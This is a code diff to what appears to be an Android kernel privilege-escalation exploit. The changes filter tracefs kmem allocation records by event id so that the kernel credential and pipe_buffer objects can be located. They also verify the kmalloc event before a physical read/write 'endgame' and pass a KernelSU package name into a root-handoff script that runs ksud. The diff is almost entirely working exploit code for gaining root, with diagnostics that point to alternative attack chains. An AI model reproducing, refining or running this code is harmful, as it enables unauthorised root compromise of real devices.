@@ -238,6 +238,12 @@ static int g_root_ok;
 static int g_diag;
 static unsigned long long g_child_task;
 static unsigned g_t_page_alloc, g_t_page_free;
+/* Event ids read from the per-event `id` files (0 = unreadable; the layout
+ * scanners then keep their historical unfiltered behaviour). Used to keep
+ * kmem:kmalloc records (identical payload layout, see physrw_kmalloc_events)
+ * from poisoning the kmem_cache_alloc scans when a ksu handoff in this boot
+ * pre-armed the kmalloc events for a pipe-physrw follow-up. */
+static unsigned g_t_kmem_alloc, g_t_kmalloc, g_t_kmalloc_node;
 /* Name of the built-in anchor table picked for this build ("none" when the
  * build has no table and nothing came from kallsyms / ic-syms.txt). */
 static const char *g_anchor_table = "none";
@@ -344,21 +350,59 @@ static unsigned long long u64(const unsigned char *b, size_t o)
     return v;
 }
 
-/* Read an event's enable file: 0 / 1 when readable, -1 when not. */
-static int event_enabled_state(const char *ev)
+/* Tracefs per-event metadata, when this build exposes it to the shell
+ * (the ids are assigned at boot and the payload scanners otherwise match
+ * records by shape alone).  Returns 0 when the id file is unreadable. */
+static unsigned trace_event_id(const char *event)
 {
-    char p[128], v[8];
-    int fd, r = -1;
+    char path[128], buf[16];
+    int fd;
+    ssize_t n;
 
-    snprintf(p, sizeof(p), TR "/events/kmem/%s/enable", ev);
-    fd = open(p, O_RDONLY);
+    snprintf(path, sizeof(path), TR "/events/kmem/%s/id", event);
+    fd = open(path, O_RDONLY);
+    if (fd < 0)
+        return 0;
+    n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return 0;
+    buf[n] = '\0';
+    return (unsigned)(atoi(buf) & 0xffff);
+}
+
+/* Enable-state read-back: 1 = on, 0 = off, -1 = unreadable (missing or
+ * inaccessible).  Reads are how the shell context observes tracefs state
+ * even when writes are refused. */
+static int trace_event_state(const char *event)
+{
+    char path[128], buf[8];
+    int fd;
+    ssize_t n;
+
+    snprintf(path, sizeof(path), TR "/events/kmem/%s/enable", event);
+    fd = open(path, O_RDONLY);
     if (fd < 0)
         return -1;
-    memset(v, 0, sizeof(v));
-    if (read(fd, v, sizeof(v) - 1) > 0)
-        r = atoi(v);
+    n = read(fd, buf, sizeof(buf) - 1);
     close(fd);
-    return r;
+    if (n <= 0)
+        return -1;
+    buf[n] = '\0';
+    return buf[0] == '1' ? 1 : 0;
+}
+
+static void read_kmem_event_ids(void)
+{
+    g_t_kmem_alloc = trace_event_id("kmem_cache_alloc");
+    g_t_kmalloc = trace_event_id("kmalloc");
+    g_t_kmalloc_node = trace_event_id("kmalloc_node");
+    logf("[ids] kmem event ids: kmem_cache_alloc=%u kmalloc=%u "
+         "kmalloc_node=%u%s\n",
+         g_t_kmem_alloc, g_t_kmalloc, g_t_kmalloc_node,
+         (g_t_kmem_alloc || g_t_kmalloc || g_t_kmalloc_node)
+             ? ""
+             : " (id files unreadable; layout scans stay unfiltered)");
 }
 
 /* kmem:kmalloc / kmem:kmalloc_node events, owned exclusively by the
@@ -379,7 +423,17 @@ static int event_enabled_state(const char *ev)
  * discovery stages only ever *looked* like they armed their events because
  * the page/cache events were already on.  So the enable now goes through
  * every path that exists, prefers whichever one verifies, and reports the
- * exact errno of each failure instead of a bare boolean. */
+ * exact errno of each failure instead of a bare boolean.
+ *
+ * A set_event enable outlives the process (the tracing instance is global):
+ * once it succeeds, kmem:kmalloc stays armed for the rest of the boot, and
+ * the disable below can be refused on builds where the events/ tree is not
+ * writable.  Two consequences: the discovery stages read the event ids and
+ * filter the kmem_cache_alloc scans by id (g_t_kmem_alloc, see
+ * read_kmem_event_ids), so pre-armed kmalloc records can no longer poison
+ * the cred discovery; and the endgame checks the armed state up front
+ * (physrw_window_armed) instead of staging a window that can never
+ * contain the array record. */
 static int physrw_kmalloc_events(int on)
 {
     int r_file, r_set, e_file = 0, e_set = 0, state;
@@ -413,7 +467,7 @@ static int physrw_kmalloc_events(int on)
 
     if (!on)
         return 0;
-    state = event_enabled_state("kmalloc");
+    state = trace_event_state("kmalloc");
     if (state == 1)
         return 0; /* verified on */
     if (state < 0 && (!r_file || !r_set))
@@ -441,6 +495,17 @@ static void enable_events(void)
     /* Clear a leftover from a run that died inside its endgame window --
      * the enable outlives the process; see physrw_kmalloc_events above. */
     (void)physrw_kmalloc_events(0);
+    read_kmem_event_ids();
+    /* Boot-state visibility in one line: which kmem events are actually
+     * on after the arm attempt (1/0/-1 = on/off/unreadable).  A "1" for
+     * kmalloc means a root handoff pre-armed it for a same-boot physrw
+     * run; a "0" after accepted trigger writes means this build keeps
+     * the always-on set on from boot and the triggers were no-ops. */
+    logf("[ids] event states: kmem_cache_alloc=%d mm_page_alloc=%d "
+         "kmalloc=%d\n",
+         trace_event_state("kmem_cache_alloc"),
+         trace_event_state("mm_page_alloc"),
+         trace_event_state("kmalloc"));
 }
 
 static void drain_cpu(int cpu)
@@ -507,6 +572,11 @@ static int detect_timer_site(const unsigned char *b, size_t n, int pid)
 
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
+        /* kmem_cache_alloc records only (the id sits 4 bytes before
+         * common_pid): a pre-armed kmem:kmalloc shares this exact payload
+         * layout and would smear the low21 site vote. */
+        if (g_t_kmem_alloc && (u32(b, i - 8) & 0xffff) != g_t_kmem_alloc)
+            continue;
         req = u64(b, i + 16);
         alloc = u64(b, i + 24);
         if (req != G_TIMER_ALLOC && alloc != G_TIMER_ALLOC)
@@ -562,6 +632,9 @@ static int scan_timer_allocs(const unsigned char *b, size_t n, int pid,
 
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
+        /* kmem_cache_alloc records only: see detect_timer_site. */
+        if (g_t_kmem_alloc && (u32(b, i - 8) & 0xffff) != g_t_kmem_alloc)
+            continue;
         site = u64(b, i);
         {
             unsigned long long low = site & 0x1fffffULL;
@@ -592,6 +665,13 @@ static int scan_cred_allocs(const unsigned char *b, size_t n, int pid,
         unsigned long long site, ptr;
 
         if (u32(b, i - 12) != (unsigned)pid)
+            continue;
+        /* kmem_cache_alloc records only (id = pid - 4).  With the kmalloc
+         * events pre-armed for a same-boot pipe-physrw run, plain kmalloc
+         * records share this exact layout and the merged cred_jar sizes
+         * (0xb8/0xc0) overlap ordinary kmallocs -- without this check the
+         * pair discovery above adopts a noise pair as the cred signature. */
+        if (g_t_kmem_alloc && (u32(b, i - 16) & 0xffff) != g_t_kmem_alloc)
             continue;
         ptr = u64(b, i);
         if (!is_kernel_ptr(ptr) || u64(b, i + 8) != G_CRED_REQ)
@@ -642,6 +722,9 @@ static int collect_child_alloc_pairs(const unsigned char *b, size_t n, int pid,
         int k;
 
         if (u32(b, i - 12) != (unsigned)pid || !is_kernel_ptr(u64(b, i)))
+            continue;
+        /* kmem_cache_alloc records only: see scan_cred_allocs. */
+        if (g_t_kmem_alloc && (u32(b, i - 16) & 0xffff) != g_t_kmem_alloc)
             continue;
         r = u64(b, i + 8);
         a = u64(b, i + 16);
@@ -1509,13 +1592,13 @@ static int write_ksu_script(void)
         "}\n"
         "print_state before-ksud\n"
         "grep -E '^Cap' /proc/self/status\n"
-        "PKG=me.weishu.kernelsu\n"
+        "PKG=${IC_KSU_PKG:-me.weishu.kernelsu}\n"
         "APK=$(pm path \"$PKG\" 2>/dev/null | head -1 | cut -d: -f2)\n"
         "KSUD=''\n"
         "if [ -n \"$APK\" ]; then "
         "KSUD=\"$(dirname \"$APK\")/lib/arm64/libksud.so\"; fi\n"
-        "[ -x \"$KSUD\" ] || KSUD=$(find /data/app -path "
-        "'*/me.weishu.kernelsu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
+        "[ -x \"$KSUD\" ] || KSUD=$(find /data/app -path \"*/$PKG*/"
+        "lib/arm64/libksud.so\" 2>/dev/null | head -1)\n"
         "[ -x \"$KSUD\" ] || KSUD=/data/adb/ksu/bin/ksud\n"
         "if [ ! -f \"$KSUD\" ] && [ ! -x \"$KSUD\" ]; then echo '[ksu] ksud missing'; exit 1; fi\n"
         "# Copy ksud to /data/local/tmp so it is always executable\n"
@@ -2783,6 +2866,18 @@ static int physrw_scan_exact(const unsigned char *b, size_t n, int pid,
     {
         if (u32(b, i - 4) != (unsigned)pid)
             continue;
+        /* kmem:kmalloc / kmem:kmalloc_node records only (ids = pid - 4):
+         * the array record is a kmem:kmalloc one (kcalloc -> __kmalloc),
+         * while the always-on kmem_cache_alloc event is still armed in
+         * this window and shares the byte-identical layout -- a 640-byte
+         * kmem_cache_alloc of ours would otherwise fake the array. */
+        if (g_t_kmalloc && (u32(b, i - 8) & 0xffff) == g_t_kmalloc)
+            ; /* ours */
+        else if (g_t_kmalloc_node &&
+                 (u32(b, i - 8) & 0xffff) == g_t_kmalloc_node)
+            ; /* ours */
+        else if (g_t_kmalloc || g_t_kmalloc_node)
+            continue;
         if (u64(b, i + 16) != want || !is_kernel_ptr(u64(b, i + 8)))
             continue;
         if (!cnt)
@@ -2825,6 +2920,24 @@ static int physrw_scan_pfns(const unsigned char *b, size_t n, int pid,
             out[j] = tmp[take - 1 - j];
     }
     return cnt < max ? cnt : max;
+}
+
+/* 1 = the kmem:kmalloc event is verifiably armed for the window (the
+ * enable write took, or it was already on -- e.g. pre-armed by a ksu
+ * handoff in this boot); 0 = it exists but stays off for this uid;
+ * -1 = unusable (missing or inaccessible in both directions). */
+static int physrw_window_armed(void)
+{
+    int wrc = physrw_kmalloc_events(1);
+    int state = trace_event_state("kmalloc");
+
+    if (state == 1)
+        return 1;
+    if (state < 0 && wrc == 0)
+        return 1; /* enable accepted, state unreadable: trust the write */
+    if (state < 0)
+        return -1;
+    return 0;
 }
 
 /*
@@ -2877,11 +2990,30 @@ static int run_physrw_endgame(unsigned long long cred_va, int go_fd,
      * an event no other stage enables (kcalloc -> __kmalloc fires the
      * kmalloc event, not the always-on kmem_cache_alloc one; that event
      * mismatch, not the window order, is why real-device runs scanned
-     * 0 records).  Arm the kmalloc events for this window only. */
+     * 0 records).  Arm the kmalloc events for this window only -- and
+     * verify: a refused enable would otherwise stage a window that can
+     * never contain the array record (the PD2352C failure mode). */
     pin(g_cpu);
-    /* physrw_kmalloc_events() logs its own per-path errno detail on
-     * failure; the scan below then reports the 0-record verdict. */
-    (void)physrw_kmalloc_events(1);
+    {
+        int arm = physrw_window_armed();
+
+        if (arm < 0)
+        {
+            logf("[-] physrw: kmem:kmalloc unusable on this build (missing "
+                 "or inaccessible); the pipe_buffer record can never be "
+                 "captured -- use the fake-cred path\n");
+            return -1;
+        }
+        if (arm == 0)
+        {
+            logf("[-] physrw: kmem:kmalloc stays off (enable refused for "
+                 "this uid and no pre-arm found); the array record will "
+                 "not be in the window -- run the ksu (fake-cred) chain "
+                 "once this boot: its root handoff pre-arms the event for "
+                 "a same-boot pipe-physrw run\n");
+            return -1;
+        }
+    }
     trace_start();
     if (pipe(pfd))
     {
@@ -3087,11 +3219,33 @@ static int wait_child_main(const char *mode)
     if (!strcmp(mode, "fake") || !strcmp(mode, "diag") ||
         !strcmp(mode, "fullshell"))
     {
-        char *const envp[] = {
-            (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
-            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
-            (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
-            NULL};
+        /* The execve below replaces the whole environment, so the manager
+         * package the App chose (IC_KSU_PKG) has to be carried across
+         * explicitly for the fallback stage script; runs with PAYLOAD_CMD
+         * never take the stage-script path (their App-generated script
+         * carries the package baked in). */
+        char pkg_env_buf[128];
+        char *envp[8];
+        {
+            const char *pkg_env = getenv("IC_KSU_PKG");
+            int env_i = 0;
+
+            envp[env_i++] =
+                (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin";
+            envp[env_i++] = (char *)"HOME=/";
+            envp[env_i++] = (char *)"TMPDIR=/data/local/tmp";
+            envp[env_i++] = (char *)"ANDROID_DATA=/data";
+            envp[env_i++] = (char *)"ANDROID_ROOT=/system";
+            if (pkg_env && *pkg_env &&
+                strlen(pkg_env) + sizeof("IC_KSU_PKG=") <=
+                    sizeof(pkg_env_buf))
+            {
+                snprintf(pkg_env_buf, sizeof(pkg_env_buf), "IC_KSU_PKG=%s",
+                         pkg_env);
+                envp[env_i++] = pkg_env_buf;
+            }
+            envp[env_i] = NULL;
+        }
         int st = 0;
         pid_t w;
         int fl = 0;
@@ -3247,11 +3401,33 @@ static int wait_child_main(const char *mode)
     }
 
     {
-        char *const envp[] = {
-            (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
-            (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
-            (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
-            NULL};
+        /* The execve below replaces the whole environment, so the manager
+         * package the App chose (IC_KSU_PKG) has to be carried across
+         * explicitly for the fallback stage script; runs with PAYLOAD_CMD
+         * never take the stage-script path (their App-generated script
+         * carries the package baked in). */
+        char pkg_env_buf[128];
+        char *envp[8];
+        {
+            const char *pkg_env = getenv("IC_KSU_PKG");
+            int env_i = 0;
+
+            envp[env_i++] =
+                (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin";
+            envp[env_i++] = (char *)"HOME=/";
+            envp[env_i++] = (char *)"TMPDIR=/data/local/tmp";
+            envp[env_i++] = (char *)"ANDROID_DATA=/data";
+            envp[env_i++] = (char *)"ANDROID_ROOT=/system";
+            if (pkg_env && *pkg_env &&
+                strlen(pkg_env) + sizeof("IC_KSU_PKG=") <=
+                    sizeof(pkg_env_buf))
+            {
+                snprintf(pkg_env_buf, sizeof(pkg_env_buf), "IC_KSU_PKG=%s",
+                         pkg_env);
+                envp[env_i++] = pkg_env_buf;
+            }
+            envp[env_i] = NULL;
+        }
 
         /* The App passes its payload command through PAYLOAD_CMD even
          * without a KSU manager (proof command, or "sh safemode.sh ; cmd"
